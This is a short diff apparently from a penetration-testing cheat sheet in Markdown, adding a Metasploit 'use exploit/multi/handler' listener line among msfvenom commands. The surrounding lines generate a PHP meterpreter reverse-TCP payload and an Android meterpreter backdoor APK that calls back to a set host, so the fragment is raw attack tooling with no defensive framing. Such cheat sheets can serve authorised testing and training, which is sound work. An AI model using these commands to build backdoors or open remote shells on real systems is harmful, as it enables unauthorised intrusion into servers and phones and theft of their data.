@@ -186,6 +186,8 @@
 
 `msfvenom -p php/meterpreter/reverse_tcp lhost=<ip_host> lport=4444 -f raw`
 
+`use exploit/multi/handler`
+
 `msfvenom -l`
 
 `msfvenom -p android/meterpreter/reverse_tcp --platform android -a dalvik LHOST=10.10.10.11 R > Desktop/Backdoor.apk`
